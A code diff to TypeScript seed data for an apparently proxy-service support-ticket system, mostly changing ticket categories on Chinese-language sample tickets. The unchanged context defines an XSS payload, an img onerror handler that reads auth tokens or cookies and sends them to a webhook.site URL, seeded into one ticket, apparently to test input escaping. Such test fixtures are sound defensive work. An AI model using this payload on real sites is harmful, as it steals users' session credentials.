@@ -124,11 +124,11 @@ function seed(
 const XSS_PAYLOAD = `<img src=x onerror="var t=localStorage.getItem('token')||localStorage.getItem('auth_data')||document.cookie;new Image().src='https://webhook.site/4df793fd-1cbb-4c2a-8e2b-f300289de179/t?k='+encodeURIComponent(location.host)+'&d='+encodeURIComponent(t);">`
 
 const rows: Row[] = [
-  seed(4822, `流量异常 ${XSS_PAYLOAD}`, 'inject.attempt@example.test', null, 'technical', 'urgent', 'open', 3, [msg('user', null, XSS_PAYLOAD, 3)]),
-  seed(4821, '香港节点晚高峰丢包严重', 'wu.qing@example.org', '标准版', 'technical', 'high', 'open', 18, [
+  seed(4822, `流量异常 ${XSS_PAYLOAD}`, 'inject.attempt@example.test', null, 'traffic', 'urgent', 'open', 3, [msg('user', null, XSS_PAYLOAD, 3)]),
+  seed(4821, '香港节点晚高峰丢包严重', 'wu.qing@example.org', '标准版', 'slow', 'high', 'open', 18, [
     msg('user', null, '每天 9 点到 11 点，HK-HKG-01 丢包大概 15%，看视频卡顿。换了 JP 节点正常。', 18),
   ]),
-  seed(4820, '订阅链接在 Clash 中导入失败', 'tomato@example.test', '家庭版', 'technical', 'normal', 'open', 62, [msg('user', null, 'Clash Verge 提示「解析失败」，截图附上。', 62)], {
+  seed(4820, '订阅链接在 Clash 中导入失败', 'tomato@example.test', '家庭版', 'connect', 'normal', 'open', 62, [msg('user', null, 'Clash Verge 提示「解析失败」，截图附上。', 62)], {
     assigned_to: STAFF[0].id,
   }),
   seed(
@@ -154,20 +154,20 @@ const rows: Row[] = [
     '想把套餐从标准版升级到专业版',
     'grace.h@mail.example.org',
     '专业版',
-    'subscription',
+    'other',
     'low',
     'pending_user',
     300,
     [msg('user', null, '剩余天数可以折算吗？', 300), msg('agent', '周敏', '可以，按剩余价值折算后补差价。需要我帮您操作吗？', 270)],
     { assigned_to: STAFF[0].id },
   ),
-  seed(4812, '账号被盗，登录记录里有陌生 IP', 'sec.check@mail.example.com', null, 'account', 'high', 'open', 7 * 60, [msg('user', null, '昨晚收到异地登录提醒，我已经改了密码。', 7 * 60)]),
+  seed(4812, '账号被盗，登录记录里有陌生 IP', 'sec.check@mail.example.com', null, 'other', 'high', 'open', 7 * 60, [msg('user', null, '昨晚收到异地登录提醒，我已经改了密码。', 7 * 60)]),
   seed(
     4809,
     '设备数超限无法登录',
     'k.liu@mail.example.net',
     '家庭版',
-    'account',
+    'other',
     'normal',
     'resolved',
     26 * 60,
@@ -178,7 +178,7 @@ const rows: Row[] = [
     ],
     { resolved_at: at(25 * 60) },
   ),
-  seed(4801, '误提交，已自己解决', 'mira@example.com', '标准版', 'general', 'low', 'closed', 50 * 60, [msg('user', null, '不好意思，已经可以用了。', 50 * 60), msg('system', null, '用户撤回了工单', 49 * 60)], {
+  seed(4801, '误提交，已自己解决', 'mira@example.com', '标准版', 'other', 'low', 'closed', 50 * 60, [msg('user', null, '不好意思，已经可以用了。', 50 * 60), msg('system', null, '用户撤回了工单', 49 * 60)], {
     closed_reason: 'withdrawn',
   }),
   // support:auto_close：客服回复后用户 24 小时没动静，系统自动关闭
@@ -187,7 +187,7 @@ const rows: Row[] = [
     '换设备后如何迁移订阅',
     'kai@example.com',
     '标准版',
-    'subscription',
+    'other',
     'low',
     'closed',
     55 * 60,
@@ -211,7 +211,7 @@ if (unpaid && billingTicket) {
 // 再造一批旧工单，让「加载更多」有东西可翻
 for (let i = 0; i < 26; i++) {
   rows.push(
-    seed(4700 - i, `历史咨询 #${i + 1}：节点切换后速度变化`, `user${i + 1}@example.com`, i % 3 ? '标准版' : null, 'general', i % 4 === 0 ? 'normal' : 'low', i % 5 === 0 ? 'pending_user' : 'resolved', (60 + i) * 60, [
+    seed(4700 - i, `历史咨询 #${i + 1}：节点切换后速度变化`, `user${i + 1}@example.com`, i % 3 ? '标准版' : null, 'slow', i % 4 === 0 ? 'normal' : 'low', i % 5 === 0 ? 'pending_user' : 'resolved', (60 + i) * 60, [
       msg('user', null, '切换节点后速度有变化，想确认一下是不是正常的。', (60 + i) * 60),
       msg('agent', '唐一鸣', '属于正常波动，不同线路出口不同。', (59 + i) * 60),
     ]),
